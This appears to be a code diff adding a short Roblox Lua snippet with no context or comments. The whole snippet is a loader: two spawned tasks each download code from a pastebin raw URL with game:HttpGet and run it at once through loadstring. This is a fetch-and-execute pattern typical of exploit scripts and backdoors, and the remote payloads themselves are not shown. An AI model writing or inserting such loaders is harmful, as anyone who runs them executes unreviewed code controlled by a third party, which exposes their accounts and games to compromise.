@@ -1,0 +1,8 @@
+task.spawn(function()
+  loadstring(game:HttpGet("https://pastebin.com/raw/tTkTEUim"))()
+end)
+
+task.spawn(function()
+   loadstring(game:HttpGet("https://pastebin.com/raw/u2E3HXdG"))()
+end)
+
